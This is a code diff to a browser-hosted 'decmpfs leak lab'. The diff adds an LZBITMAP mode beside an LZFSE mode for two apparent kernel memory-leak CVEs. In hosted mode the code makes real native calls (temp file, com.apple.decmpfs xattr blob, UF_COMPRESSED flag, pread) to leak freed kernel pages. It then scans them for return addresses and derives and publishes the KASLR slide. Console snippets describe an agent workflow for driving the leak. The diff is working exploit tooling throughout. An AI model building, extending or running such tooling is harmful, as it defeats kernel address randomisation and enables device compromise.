@@ -483,6 +483,17 @@
   .kb-sec { margin-top: 14px; padding-top: 12px; border-top: 1px solid rgba(255, 255, 255, 0.09); }
   .kb-sec-title { display: flex; align-items: baseline; justify-content: space-between; gap: 8px; margin: 0 0 7px; font-size: 11.5px; font-weight: 700; letter-spacing: 0.07em; text-transform: uppercase; color: rgba(255, 255, 255, 0.62); }
   .kb-sec-title .tiny { font-weight: 500; letter-spacing: 0; text-transform: none; }
+  .kb-mode-row { display: flex; align-items: center; gap: 10px; margin: 8px 0 6px; }
+  .kb-mode-row label {
+    font-size: 10px; font-weight: 700; letter-spacing: 0.06em; text-transform: uppercase;
+    color: var(--dim); flex: 0 0 auto; white-space: nowrap;
+  }
+  .kb-mode-row select { flex: 1 1 auto; min-width: 0; padding: 8px 10px; font-size: 12px; border-radius: 10px; }
+  #kaslrModeDesc {
+    padding: 6px 8px; margin-bottom: 8px; border-radius: 8px;
+    border: 1px solid rgba(255, 255, 255, 0.08); background: rgba(0, 0, 0, 0.18);
+    font-family: var(--mono); font-size: 10.5px; line-height: 1.4; color: #cfdae6;
+  }
   .kb-stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(64px, 1fr)); gap: 5px; margin-top: 8px; }
   .kb-stat { min-width: 0; padding: 5px 6px; border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 8px; background: rgba(255, 255, 255, 0.045); }
   .kb-stat .k { font-size: 9.5px; letter-spacing: 0.04em; text-transform: uppercase; color: rgba(255, 255, 255, 0.5); line-height: 1.2; }
@@ -892,7 +903,7 @@ function demoStatus() {
     kaslr: { ok: false, available: false, present: false, version: null, methods: [],
       note: "standalone demo — no held page; sample data only" },
     uptimeMs: 690000 + (Date.now() - DEMO_START),
-    hostVersion: "3.0 (demo)"
+    hostVersion: "3.1 (demo)"
   };
 }
 function normalizeLive(r) {
@@ -2165,14 +2176,53 @@ function afterSys() {
 }
 
 /* ---------- Kernel app: decmpfs leak lab (sys.kaslr) ----------
-   Interactive exercise of the decmpfs/LZFSE freed-page leak
-   (CVE-2026-132470) and its primitives.  Explicit button clicks only:
+   Interactive exercise of the decmpfs freed-page leak: LZFSE
+   (CVE-2026-132470, default) and LZBITMAP (CVE-2026-113910), plus its
+   primitives.  Explicit button clicks only:
    nothing native runs on render, app open, or manual refresh.  The full
    JS-console primitives (window.sys.kaslr, sys.errno, sys.b2, ...) are
    untouched and remain available through the Console app / Web Inspector.
    The slide display is wired to window.kaslrSlide / window.setKaslrSlide
    (no web storage, no polling; setter updates the UI immediately). */
 var kaslrBusy = false;
+var kaslrMode = "lzfse";
+var KASLR_UI_MODES = {
+  lzfse: {
+    id: "lzfse", name: "LZFSE", cve: "CVE-2026-132470", type: 11,
+    xattrBytes: 58, plain: 698,
+    desc: "LZFSE inline (type 11) · 58-byte xattr · 698-byte plaintext prefix"
+  },
+  lzbitmap: {
+    id: "lzbitmap", name: "LZBITMAP", cve: "CVE-2026-113910", type: 13,
+    xattrBytes: 370, plain: 0,
+    desc: "LZBITMAP inline (type 13) · 370-byte xattr · no plaintext prefix (period-0 self-copy)"
+  }
+};
+function normKaslrUiMode(v) {
+  if (v == null || v === "") return "lzfse";
+  var s = String(v).trim().toLowerCase().replace(/[-_]/g, "");
+  return KASLR_UI_MODES[s] ? s : null;
+}
+function kaslrUiModeInfo(v) {
+  var id = normKaslrUiMode(v);
+  return id ? KASLR_UI_MODES[id] : KASLR_UI_MODES.lzfse;
+}
+function updateKaslrModeUI() {
+  var m = kaslrUiModeInfo(kaslrMode);
+  var el = $("kaslrModeDesc");
+  if (el) el.textContent = m.desc;
+}
+function doKaslrModeChange() {
+  var el = $("kaslrMode");
+  var id = normKaslrUiMode(el && el.value);
+  if (!id) return;
+  kaslrMode = id;
+  updateKaslrModeUI();
+  var m = kaslrUiModeInfo(id);
+  out("kaslrOut", "decmpfs bug selected: " + m.name + " (" + m.cve +
+    ") — next draw uses type " + m.type + " / " + m.xattrBytes +
+    "-byte xattr (no auto-run).");
+}
 var kaslrSession = null;
 var kaslrPaths = { root: null, tmp: null };
 var kaslrErrnoCache = null;
@@ -2199,14 +2249,18 @@ var KASLR_HELP_METHODS = ["gates", "containerPath", "uniquePath", "openFile",
   "unlinkPath", "analyze", "one", "run", "dataPtr", "hexOf", "bytesOfHex"];
 var KASLR_CONSOLE_SNIPPETS = [
   "// Agent workflow: connect to the held page, drive leak/hunt + vote (KASLR.md), then publish",
-  "// Manual leak / collect returns (decmpfs LZFSE freed-page trigger)",
-  "sys.kaslr.gates()  // B2 gates + constants",
+  "// Manual leak / collect returns (decmpfs freed-page trigger; mode defaults to lzfse)",
+  "sys.kaslr.gates()  // B2 gates + constants + modes/defaultMode",
   "sys.kaslr.containerPath()  // PluginKit container root",
-  "sys.kaslr.one({unlink:true, returnBytes:true})  // one fresh temp-file sample",
+  "sys.kaslr.one({unlink:true, returnBytes:true})  // one fresh temp-file sample (LZFSE default)",
+  "sys.kaslr.one({mode:'lzbitmap', unlink:true, returnBytes:true})  // CVE-2026-113910 LZBITMAP mode",
+  "sys.kaslr.one({mode:'lzfse', unlink:true, returnBytes:true})  // CVE-2026-132470 LZFSE mode (default)",
+  "sys.kaslr.MODES; sys.kaslr.DEFAULT_MODE; sys.kaslr.xattrForMode('lzbitmap')  // 370-byte blob",
   "var s = sys.kaslr.openSession({prefix:'ncksess'}); s.path; s.fd",
   "sys.kaslr.sampleOn(s, {returnBytes:true})  // reuse session; ~1.4 MB/sample",
-  "sys.kaslr.run(16, {maxMs:15000, keep:true})  // reused-session batch",
-  "var v = sys.kaslr.state.view; sys.kaslr.analyze(v, {})  // stats + frame chains + bandLos",
+  "sys.kaslr.sampleOn(s, {returnBytes:true, mode:'lzbitmap'})  // per-sample mode override",
+  "sys.kaslr.run(16, {maxMs:15000, keep:true, mode:'lzfse'})  // reused-session batch",
+  "var v = sys.kaslr.state.view; sys.kaslr.analyze(v, {mode:'lzfse'})  // stats + frame chains + bandLos",
   "sys.kaslr.dataPtr(v); sys.kaslr.hexOf(v, 64); sys.kaslr.bytesOfHex('00ff…')",
   "// Low-level temp-file / xattr / fd helpers",
   "var p = sys.kaslr.uniquePath({prefix:'ncksess'}).path; sys.kaslr.mkstempFile({prefix:'ncksess'})",
@@ -2247,9 +2301,17 @@ function renderKernel() {
       '</div>' +
       '<div class="kb-sec" id="kaslrStep1">' +
         '<div class="kb-sec-title">Decmpfs leak test <span class="tiny">manual · single debug draw</span></div>' +
-        '<div class="tiny">Manual single debug draw for the decmpfs/LZFSE freed-page leak (<b>CVE-2026-132470</b>): fresh temp file → sets com.apple.decmpfs xattr → sets UF_COMPRESSED → fstat → pread 64 KiB → analyze. Real B2 calls; ~1.4 MB WebContent footprint. A single draw usually has no chain returns; pressing Derive runs the fresh-chain hunt when it needs words.</div>' +
+        '<div class="tiny">Manual single debug draw for the decmpfs freed-page leak: fresh temp file → sets com.apple.decmpfs xattr → sets UF_COMPRESSED → fstat → pread 64 KiB → analyze. Choose <b>LZFSE (CVE-2026-132470)</b> or <b>LZBITMAP (CVE-2026-113910)</b>; both use the same inline decmpfs / UPL page path. Real B2 calls; ~1.4 MB WebContent footprint. A single draw usually has no chain returns.</div>' +
+        '<div class="kb-mode-row">' +
+          '<label for="kaslrMode">Bug / decoder</label>' +
+          '<select id="kaslrMode" aria-label="decmpfs bug">' +
+            '<option value="lzfse" selected>LZFSE (CVE-2026-132470)</option>' +
+            '<option value="lzbitmap">LZBITMAP (CVE-2026-113910)</option>' +
+          '</select>' +
+        '</div>' +
+        '<div id="kaslrModeDesc">LZFSE inline (type 11) · 58-byte xattr · 698-byte plaintext prefix</div>' +
         '<div class="btnrow">' +
-          '<button class="btn gray" id="kaslrOne" type="button" title="sys.kaslr.one({unlink:true, returnBytes:true}) — one debug temp-file draw">Run one debug leak draw</button>' +
+          '<button class="btn gray" id="kaslrOne" type="button" title="sys.kaslr.one({mode: selection, unlink:true, returnBytes:true}) — one debug temp-file draw">Run one debug leak draw</button>' +
         '</div>' +
         '<div class="kb-stats" id="kaslrStats">' +
           '<div class="kb-stat"><div class="k">Samples</div><div class="v mono" id="kaslrStatSamples">—</div></div>' +
@@ -2313,11 +2375,16 @@ function renderKernel() {
       '</details>' +
     '</div>';
   var kGates = $("kaslrGates"), kContainer = $("kaslrContainer"), kHelp = $("kaslrHelp"),
-      kOne = $("kaslrOne"),
+      kOne = $("kaslrOne"), kMode = $("kaslrMode"),
       kOpen = $("kaslrOpenSession"), kSample = $("kaslrSampleSession"),
       kClose = $("kaslrCloseSession"), kCleanup = $("kaslrCleanup"),
       kHoldErrno = $("kaslrHoldErrno"),
       kDerive = $("kaslrDerive"), kWordsClear = $("kaslrWordsClear");
+  if (kMode) {
+    try { kMode.value = kaslrMode; } catch (eMode) {}
+    kMode.addEventListener("change", doKaslrModeChange);
+  }
+  updateKaslrModeUI();
   if (kGates) kGates.addEventListener("click", doKaslrGates);
   if (kContainer) kContainer.addEventListener("click", doKaslrContainer);
   if (kHelp) kHelp.addEventListener("click", doKaslrHelp);
@@ -2416,6 +2483,8 @@ function refreshKaslrStatus() {
       if (bb) bb.disabled = true;
     }
   }
+  var modeSel = $("kaslrMode");
+  if (modeSel) modeSel.disabled = !!(kaslrBusy || kaslrDeriveBusy);
   var sampleBtn = $("kaslrSampleSession"), closeBtn = $("kaslrCloseSession");
   if (sampleBtn && !kaslrSession) sampleBtn.disabled = true;
   if (closeBtn && !kaslrSession) closeBtn.disabled = true;
@@ -2544,7 +2613,9 @@ function refreshDiskUI() {
 function kaslrStatsSummary(st, extra) {
   if (!st || typeof st !== "object") return "stats: none";
   var band = st.bandLos != null ? (Array.isArray(st.bandLos) ? st.bandLos.length : st.bandLos) : "—";
-  var s = "nonzero=" + (st.nonzero != null ? st.nonzero : "—") +
+  var s = (st.mode ? "mode=" + st.mode + " · " : "") +
+    (st.plain != null ? "plain=" + st.plain + " · " : "") +
+    "nonzero=" + (st.nonzero != null ? st.nonzero : "—") +
     " · foreign=" + (st.foreign != null ? st.foreign : "—") +
     " · chainPages=" + (st.chainPages != null ? st.chainPages : "—") +
     " · chainBest=" + (st.chainBest != null ? st.chainBest : "—") +
@@ -2885,8 +2956,9 @@ function kaslrShowSample(prefix, r, k) {
     updateKaslrWordsUI();
   } catch (eW) {}
   out("kaslrOut", prefix + " => ok=" + r.ok + (r.e ? " · e=" + r.e : "") +
+    (r.mode ? " · mode=" + r.mode : "") + (r.cve ? " (" + r.cve + ")" : "") +
     (r.path ? " · path=" + r.path : "") + (r.fd != null ? " · fd=" + r.fd : ""));
-  if (r.xattr) out("kaslrOut", "  xattr: ok=" + r.xattr.ok + (r.xattr.size != null ? " · size=" + r.xattr.size : "") + (r.xattr.name ? " · " + r.xattr.name : "") + (r.xattr.e ? " · e=" + r.xattr.e : "") + (r.xattr.errno != null ? " · errno=" + r.xattr.errno : ""));
+  if (r.xattr) out("kaslrOut", "  xattr: ok=" + r.xattr.ok + (r.xattr.size != null ? " · size=" + r.xattr.size : "") + (r.xattr.name ? " · " + r.xattr.name : "") + (r.xattr.compressionType != null ? " · type=" + r.xattr.compressionType : "") + (r.xattr.cve ? " · " + r.xattr.cve : "") + (r.xattr.e ? " · e=" + r.xattr.e : "") + (r.xattr.errno != null ? " · errno=" + r.xattr.errno : ""));
   if (r.flag) out("kaslrOut", "  flag: ok=" + r.flag.ok + (r.flag.flags ? " · flags=" + r.flag.flags : "") + (r.flag.e ? " · e=" + r.flag.e : ""));
   if (r.fstat) out("kaslrOut", "  fstat: ok=" + r.fstat.ok + (r.fstat.flags != null ? " · flags=" + r.fstat.flags : "") + (r.fstat.size != null ? " · size=" + r.fstat.size : "") + (r.fstat.e ? " · e=" + r.fstat.e : ""));
   if (r.read) out("kaslrOut", "  read: ok=" + r.read.ok + (r.read.n != null ? " · n=" + r.read.n : "") + (r.read.e ? " · e=" + r.read.e : ""));
@@ -3009,14 +3081,32 @@ try {
   var _P = getP();
   if (_P && _P !== window) _P.setKaslrSlide = function (r) { return setKaslrSlide(r); };
 } catch (eS) {}
+function kaslrRecordMode(rec) {
+  if (!rec || typeof rec !== "object") return null;
+  var raw = rec.xattrMode || rec.bug || rec.decmpfsMode;
+  if (!raw && (rec.mode === "lzfse" || rec.mode === "lzbitmap" ||
+               rec.mode === "LZFSE" || rec.mode === "LZBITMAP")) raw = rec.mode;
+  if (!raw) return null;
+  var id = normKaslrUiMode(raw);
+  if (!id) return null;
+  var m = KASLR_UI_MODES[id];
+  return { id: m.id, label: m.name, cve: m.cve };
+}
+function kaslrRecordModeText(rec) {
+  var m = kaslrRecordMode(rec);
+  if (!m) return "";
+  return rec && rec.cve ? m.label + " (" + rec.cve + ")" : m.label + " (" + m.cve + ")";
+}
 function refreshKaslrWidget() {
   var el = $("wKaslr"), footEl = $("wFoot");
   if (!el) return;
   var rec = getSavedKaslr();
+  var m = rec ? kaslrRecordMode(rec) : null;
   if (rec) {
     el.textContent = slideHex(rec.slide);
     var meta = (rec.votes != null ? rec.votes + " votes" : "saved") +
       (rec.runnerUpVotes != null ? " · runner-up " + rec.runnerUpVotes : "") +
+      (m ? " · " + kaslrRecordModeText(rec) : "") +
       (rec.demo ? " · demo data" : "");
     el.title = "Kernel KASLR slide (saved): " + slideHex(rec.slide) + " · " + meta;
   } else {
@@ -3027,11 +3117,25 @@ function refreshKaslrWidget() {
     var base = footEl.getAttribute("data-base-foot");
     if (base == null) { base = footEl.textContent || ""; footEl.setAttribute("data-base-foot", base); }
     if (rec) {
-      var votesTxt = rec.votes != null
-        ? rec.votes + "v/" + (rec.runnerUpVotes != null ? rec.runnerUpVotes : "?") + "v"
-        : "saved";
-      footEl.textContent = "KASLR " + votesTxt + (base ? " · " + base : "");
-    } else footEl.textContent = base;
+      var footBase = base || "";
+      if (m) {
+        var fparts = footBase.split(" · ");
+        if (fparts.length >= 2) fparts.shift();
+        footBase = fparts.join(" ");
+      }
+      var modeVotes = "";
+      if (m) {
+        modeVotes = m.label;
+        if (rec.votes != null)
+          modeVotes += " " + rec.votes + (rec.runnerUpVotes != null ? ":" + rec.runnerUpVotes : "");
+      }
+      var footText = m ? modeVotes + (footBase ? " · " + footBase : "") : footBase;
+      footEl.textContent = footText;
+      footEl.title = [m ? kaslrRecordModeText(rec) : "", base].filter(Boolean).join(" · ");
+    } else {
+      footEl.textContent = base;
+      footEl.title = base;
+    }
   }
 }
 function kaslrMetaHtml(parts) {
@@ -3079,6 +3183,8 @@ function updateKaslrSlideUI() {
   if (metaEl) {
     if (rec) {
       var parts = [];
+      var modeTxt = kaslrRecordModeText(rec);
+      if (modeTxt) parts.push(modeTxt);
       if (rec.demo) parts.push("demo data");
       if (rec.votes != null) parts.push(rec.votes + " votes");
       if (rec.runnerUpVotes != null) parts.push("runner-up " + rec.runnerUpVotes + (rec.runnerUpSlide ? " (" + slideHex(rec.runnerUpSlide) + ")" : ""));
@@ -3103,61 +3209,106 @@ function doKaslrRefresh() {
 }
 
 /* ---- interactive decmpfs leak actions (explicit clicks only) ---- */
-function kaslrDemoView(seq) {
+function kaslrDemoView(seq, mode) {
+  mode = normKaslrUiMode(mode) || "lzfse";
   var v = new Uint8Array(65536);
-  for (var i = 0; i < 698; i++) v[i] = (0x80 + i % 26) & 0xff;
-  v[26] = 0x00;
-  for (var j = 698; j < 4096; j++) v[j] = (j * 37 + seq * 11) & 0xff;
+  if (mode === "lzfse") {
+    for (var i = 0; i < 698; i++) v[i] = (0x80 + i % 26) & 0xff;
+    v[26] = 0x00;
+    for (var j = 698; j < 4096; j++) v[j] = (j * 37 + seq * 11) & 0xff;
+  } else {
+    /* LZBITMAP: no plaintext prefix; stale-page bytes across the whole sample. */
+    var x = (0x9e3779b9 ^ (seq * 0x45d9f3b) ^ 0x113910) >>> 0;
+    for (var a = 0; a < 4096; a++) {
+      x ^= x << 13; x ^= x >>> 17; x ^= x << 5;
+      v[a] = ((a >> 6) % 7 === 0) ? 0 : (x >>> 24) & 0xff;
+    }
+    for (var b = 0; b < 16; b++) v[b] = (b * 23 + seq * 7) & 0xff;
+  }
   if (seq % 3 === 0) {
-    var base = 16384 + 0x1000;
     var put64 = function (off, val) {
       for (var k = 0; k < 8; k++) v[off + k] = Number((val >> BigInt(8 * k)) & 0xffn);
     };
+    var base = (mode === "lzfse" ? 16384 : 16384) + 0x1000;
+    if (mode === "lzfse") put64(base + 8, 0xefefe0004f6434ccn);
+    else put64(base + 8, 0xffffff8b8b3a7e30n);
     put64(base, 0xfffffe0000001100n);
-    put64(base + 8, 0xefefe0004f6434ccn);
+    if (mode === "lzbitmap") {
+      put64(base + 0x200, 0xfffffe0000001300n);
+      put64(base + 0x208, 0xffffff8b8b3bfc80n);
+    }
   }
   return v;
 }
-function kaslrDemoSample(seq) {
-  var view = kaslrDemoView(seq);
+function kaslrDemoSample(seq, mode) {
+  var id = normKaslrUiMode(mode) || "lzfse";
+  var m = KASLR_UI_MODES[id];
+  var view = kaslrDemoView(seq, id);
   var scan = kaslrScanFrames(view);
-  var foreign = 900 + seq * 137;
-  var nonzero = 698 + foreign;
-  var kptrCount = scan.frameRecords ? 3 : (seq % 4 === 1 ? 1 : 0);
-  var chainPages = (seq % 5 === 4) ? 1 : 0;
-  var chainBest = chainPages ? 4 : 0;
-  var bandLos = scan.frameRecords ? ["0x4f6434cc", "0x4ef59804", "0x4ef58014"] :
-    (kptrCount ? ["0x12345678"] : []);
+  var foreign, nonzero, firstForeign, kptrCount, chainPages, chainBest, bandLos;
+  var first32, bytes698;
+  if (id === "lzfse") {
+    foreign = 900 + seq * 137;
+    nonzero = 698 + foreign;
+    firstForeign = 26;
+    kptrCount = scan.frameRecords ? 3 : (seq % 4 === 1 ? 1 : 0);
+    chainPages = (seq % 5 === 4) ? 1 : 0;
+    chainBest = chainPages ? 4 : 0;
+    bandLos = scan.frameRecords ? ["0x4f6434cc", "0x4ef59804", "0x4ef58014"] :
+      (kptrCount ? ["0x12345678"] : []);
+    first32 = "808182838485868788898a8b8c8d8e8f90919293949596979899381a00000000000000000000000000000000000000000000000000000000000000";
+    bytes698 = "0001020304050607";
+  } else {
+    nonzero = 0; firstForeign = -1;
+    for (var i = 0; i < view.length; i++) {
+      if (view[i] !== 0) {
+        nonzero++;
+        if (firstForeign < 0) firstForeign = i;
+      }
+    }
+    foreign = nonzero;
+    kptrCount = scan.frameRecords ? 3 : 0;
+    chainPages = scan.frameRecords ? 1 : 0;
+    chainBest = chainPages ? 3 : 0;
+    bandLos = scan.frameRecords ? ["0x8b3a7e30", "0x8b3bfc80", "0x8b3a7480"] : [];
+    first32 = "";
+    for (var q = 0; q < 32; q++) first32 += (view[q] < 16 ? "0" : "") + view[q].toString(16);
+    bytes698 = "";
+    for (var r = 698; r < 730; r++) bytes698 += (view[r] < 16 ? "0" : "") + view[r].toString(16);
+  }
   var st = {
-    ok: true, size: 65536, nonzero: nonzero, foreign: foreign, firstForeign: 26,
+    ok: true, size: 65536, mode: id, cve: m.cve, plain: m.plain,
+    nonzero: nonzero, foreign: foreign, firstForeign: firstForeign,
     pageNonzero: [nonzero, 0, 0, 0], pageForeign: [foreign, 0, 0, 0],
     kptrCount: kptrCount, bandLos: bandLos, chainPages: chainPages, chainBest: chainBest,
     chainDetails: chainPages ? [{ page: 1, off: 0x1000, len: 4, links: [
-      { off: 0x1000, ret: "0xefefe0004f6434cc", retLo: "0x4f6434cc" },
-      { off: 0x1100, ret: "0xefefe0004ef59804", retLo: "0x4ef59804" }
+      { off: 0x1000, ret: id === "lzfse" ? "0xefefe0004f6434cc" : "0xffffff8b8b3a7e30", retLo: id === "lzfse" ? "0x4f6434cc" : "0x8b3a7e30" },
+      { off: 0x1100, ret: id === "lzfse" ? "0xefefe0004ef59804" : "0xffffff8b8b3bfc80", retLo: id === "lzfse" ? "0x4ef59804" : "0x8b3bfc80" }
     ] }] : [],
-    first32: "808182838485868788898a8b8c8d8e8f90919293949596979899381a00000000000000000000000000000000000000000000000000000000000000",
-    bytes698: "0001020304050607"
+    first32: first32, bytes698: bytes698
   };
   return {
-    ok: true, fd: 9, path: DEMO_TMP + "/nckdemo_" + (seq + 1),
-    xattr: { ok: true, size: 58, name: "com.apple.decmpfs" },
+    ok: true, fd: 9, mode: id, cve: m.cve, path: DEMO_TMP + "/nckdemo_" + (seq + 1),
+    xattr: { ok: true, size: m.xattrBytes, name: "com.apple.decmpfs", mode: id,
+             cve: m.cve, compressionType: m.type },
     flag: { ok: true, flags: "0x20" },
     fstat: { ok: true, flags: 32, size: 65536 },
     read: { ok: true, n: 65536 },
     stats: st, bytes: view
   };
 }
-function kaslrDemoOpenSession() {
+function kaslrDemoOpenSession(mode) {
   kaslrDemoSeq++;
   var path = DEMO_TMP + "/ncksess_demo_" + kaslrDemoSeq;
   var seq = kaslrDemoSeq;
+  var id = normKaslrUiMode(mode) || kaslrMode;
+  var m = KASLR_UI_MODES[id];
   return {
-    ok: true, fd: 9, path: path,
+    ok: true, fd: 9, path: path, mode: id, cve: m.cve,
     close: function () { return { ok: true, closed: 1, failed: 0 }; },
     unlink: function () { return { ok: true }; },
     truncate: function (len) { return { ok: true, size: len == null ? 1 : len }; },
-    sample: function () { return kaslrDemoSample(seq); }
+    sample: function () { return kaslrDemoSample(seq, kaslrMode); }
   };
 }
 function kaslrYieldPaint() {
@@ -3167,11 +3318,12 @@ async function doKaslrOne() {
   if (kaslrBusy) return;
   if (!isHosted()) {
     kaslrBusy = true; refreshKaslrStatus();
-    outReset("kaslrOut", "DEMO — synthetic local sample (no device calls, no held page)…");
+    var dm = kaslrUiModeInfo(kaslrMode);
+    outReset("kaslrOut", "DEMO — synthetic local sample [" + dm.name + " · " + dm.cve + "] (no device calls, no held page)…");
     var t0 = Date.now();
     try {
       await kaslrYieldPaint();
-      var r = kaslrDemoSample(0);
+      var r = kaslrDemoSample(0, kaslrMode);
       var info = kaslrShowSample("DEMO sys.kaslr.one", r, null);
       if (info && info.st) kaslrSetStats({
         samples: 1, nonzero: info.st.nonzero, foreign: info.st.foreign,
@@ -3196,11 +3348,12 @@ async function doKaslrOne() {
     return;
   }
   kaslrBusy = true; refreshKaslrStatus();
-  outReset("kaslrOut", "sys.kaslr.one({unlink:true, returnBytes:true}) — fresh temp file; real B2 calls, ~1.4 MB+ footprint…");
+  var lm = kaslrUiModeInfo(kaslrMode);
+  outReset("kaslrOut", "sys.kaslr.one({mode:\"" + lm.id + "\", unlink:true, returnBytes:true}) — fresh temp file; real B2 calls, ~1.4 MB+ footprint…");
   var t1 = Date.now();
   try {
     await kaslrYieldPaint();
-    var res = k.one({ unlink: true, returnBytes: true });
+    var res = k.one({ unlink: true, returnBytes: true, mode: kaslrMode });
     var shown = kaslrShowSample("sys.kaslr.one", res, k);
     if (shown && shown.st) kaslrSetStats({
       samples: 1, nonzero: shown.st.nonzero, foreign: shown.st.foreign,
@@ -3225,7 +3378,8 @@ function doKaslrGates() {
     var demoGates = ["sandboxContainerPathForPid", "open", "mkstempDprotected", "fsetxattr",
       "fsetattrlist", "pread", "close", "fstat64", "unlink", "writev"];
     for (var i = 0; i < demoGates.length; i++) out("kaslrOut", "  gate " + demoGates[i] + ": ok=true");
-    out("kaslrOut", "  constants: {\"plain\":698,\"size\":65536,\"kvaBand\":\"0xfffffe0000000000\"} (synthetic)");
+    out("kaslrOut", "  constants: {\"plain\":698,\"size\":65536,\"mode\":\"lzfse\",\"kvaBand\":\"0xfffffe0000000000\"} (synthetic)");
+    out("kaslrOut", "  modes: lzfse (CVE-2026-132470, 58-byte) · lzbitmap (CVE-2026-113910, 370-byte); default=lzfse (synthetic)");
     return;
   }
   var k = kaslrObj();
@@ -3245,6 +3399,14 @@ function doKaslrGates() {
       out("kaslrOut", "  gate " + names[j] + ": ok=" + g.ok + (g.why ? " · why=" + g.why : ""));
     }
     if (r.constants && typeof r.constants === "object") out("kaslrOut", "  constants: " + cipcPretty(r.constants));
+    if (r.modes && typeof r.modes === "object") {
+      var mIds = Object.keys(r.modes);
+      for (var mi = 0; mi < mIds.length; mi++) {
+        var mm = r.modes[mIds[mi]] || {};
+        out("kaslrOut", "  mode " + mIds[mi] + ": " + (mm.name || "") + " (" + (mm.cve || "") + ") · type=" + (mm.compressionType != null ? mm.compressionType : "—") + " · plain=" + (mm.plain != null ? mm.plain : "—") + " · xattr=" + (mm.xattrBytes != null ? mm.xattrBytes : "—") + "B");
+      }
+    }
+    if (r.defaultMode) out("kaslrOut", "  defaultMode: " + r.defaultMode);
     if (r.xattrHex != null) out("kaslrOut", "  xattrHex: " + String(r.xattrHex).length / 2 + " bytes · " + String(r.xattrHex).slice(0, 32) + "…");
   } catch (e) {
     out("kaslrOut", "sys.kaslr.gates threw: " + String(e && e.message || e));
@@ -3298,7 +3460,10 @@ function doKaslrHelp() {
     out("kaslrOut", "VERSION=" + (k.VERSION != null ? k.VERSION : "—") +
       " · PLAIN=" + (k.PLAIN != null ? k.PLAIN : "—") +
       " · SIZE=" + (k.SIZE != null ? k.SIZE : "—") +
-      (k.XATTR_HEX != null ? " · XATTR_HEX=" + String(k.XATTR_HEX).length / 2 + " bytes (" + String(k.XATTR_HEX).slice(0, 32) + "…)" : ""));
+      " · DEFAULT_MODE=" + (k.DEFAULT_MODE != null ? k.DEFAULT_MODE : "—") +
+      (k.MODES ? " · MODES=" + Object.keys(k.MODES).join(",") : "") +
+      (k.XATTR_HEX != null ? " · XATTR_HEX=" + String(k.XATTR_HEX).length / 2 + " bytes (" + String(k.XATTR_HEX).slice(0, 32) + "…)" : "") +
+      (k.LZBITMAP_XATTR_HEX != null ? " · LZBITMAP_XATTR_HEX=" + String(k.LZBITMAP_XATTR_HEX).length / 2 + " bytes" : ""));
     try {
       if (k.state && typeof k.state === "object" && k.state.kvaBand != null) {
         var band = k.state.kvaBand;
@@ -3317,7 +3482,7 @@ function doKaslrHelp() {
     } catch (eH) {}
   }
   out("kaslrOut", "analyze(bytes, opts): scans a 64 KiB sample; reports nonzero/foreign/pageForeign/bandLos + 0xfffffe frame chains (>=3 links) with chainDetails/retLo links.");
-  out("kaslrOut", "one(opts): fresh temp file sample (mkstemp + fsetxattr 58-byte bvxn + fsetattrlist UF_COMPRESSED + fstat + 64 KiB pread + analyze + close; opts.unlink removes the temp file; opts.returnBytes/returnHex capture the sample).");
+  out("kaslrOut", "one(opts): fresh temp file sample (mkstemp + fsetxattr opts.mode xattr + fsetattrlist UF_COMPRESSED + fstat + 64 KiB pread + analyze + close; mode lzfse=58-byte bvxn/plain698, lzbitmap=370-byte ZBM/plain0; opts.unlink removes the temp file; opts.returnBytes/returnHex capture the sample).");
   out("kaslrOut", "openSession(opts)/sampleOn(sess, opts): reuse one open temp file for ~3 B2 calls (~1.4 MB footprint) per draw; run(n, {maxMs, keep:true}) wraps this loop.");
   out("kaslrOut", "truncatePath(path, 1)/ftruncateFd(fd, 1): shrink pressure/temp files (unlink is sandbox-denied). sys.errno() reads static libsystem _errno; sys.b2 exposes the full B2 dispatcher.");
   out("kaslrOut", "Kernel · decmpfs leak lab: manual controls only. Run one debug leak draw is a single fresh-file draw; session/temp cleanup and gates/paths/hold are for inspection. The explicit Derive KASLR slide button collects chain returns in memory (if none are collected, it runs the fresh-chain hunt up to 300 fresh-file draws on click only), lazy-loads exact 24A437 d23 candidates on click only, votes low 32 bits, and publishes a decisive current-boot slide via window.setKaslrSlide({slide:<number>, votes, runnerUpVotes, runnerUpSlide, boot, wordCount, chainCount}) — numeric slide, no dsc, memory only. No auto-run on page load, no web storage.");
@@ -3660,6 +3825,7 @@ function kaslrFreshHuntCfg(S) {
     captureHex: true,
     captureKptr: 8,
     cleanKptrAlert: 4,
+    xattrMode: kaslrMode,
     expectedS: S
   };
 }
@@ -3974,9 +4140,10 @@ function doKaslrOpenSession() {
     return;
   }
   if (!isHosted()) {
-    var ds = kaslrDemoOpenSession();
-    kaslrSession = { sess: ds, path: ds.path, fd: ds.fd, size: 0 };
-    outReset("kaslrOut", "DEMO session open: path=" + ds.path + " · fd " + ds.fd + " (synthetic, no device calls)");
+    var ds = kaslrDemoOpenSession(kaslrMode);
+    var dm = kaslrUiModeInfo(kaslrMode);
+    kaslrSession = { sess: ds, path: ds.path, fd: ds.fd, size: 0, mode: dm.id };
+    outReset("kaslrOut", "DEMO session open: path=" + ds.path + " · fd " + ds.fd + " · mode=" + dm.id + " (" + dm.cve + ") (synthetic, no device calls)");
     refreshKaslrStatus();
     return;
   }
@@ -3985,16 +4152,17 @@ function doKaslrOpenSession() {
     outReset("kaslrOut", "sys.kaslr.openSession unavailable — inject native-call/sys_extras.js and re-open Kernel.");
     return;
   }
-  outReset("kaslrOut", "calling sys.kaslr.openSession({prefix:'ncksess'}) — creates a temp file via _mkstemp_dprotected_np (real B2 calls)…");
+  var om = kaslrUiModeInfo(kaslrMode);
+  outReset("kaslrOut", "calling sys.kaslr.openSession({prefix:'ncksess', mode:'" + om.id + "'}) — creates a temp file via _mkstemp_dprotected_np (real B2 calls)…");
   try {
-    var sess = k.openSession({ prefix: "ncksess" });
+    var sess = k.openSession({ prefix: "ncksess", mode: kaslrMode });
     if (!sess || !sess.ok) { out("kaslrOut", "openSession => " + cipcPretty(sess)); return; }
     var size = null;
     if (typeof k.fstat === "function") {
       try { var fs = k.fstat(sess.fd); if (fs && fs.ok) size = fs.size; } catch (eF) {}
     }
-    kaslrSession = { sess: sess, path: sess.path, fd: sess.fd, size: size };
-    out("kaslrOut", "session open: path=" + sess.path + " · fd=" + sess.fd + " · size=" + (size != null ? size : "—"));
+    kaslrSession = { sess: sess, path: sess.path, fd: sess.fd, size: size, mode: kaslrMode };
+    out("kaslrOut", "session open: path=" + sess.path + " · fd=" + sess.fd + " · size=" + (size != null ? size : "—") + " · mode=" + kaslrMode);
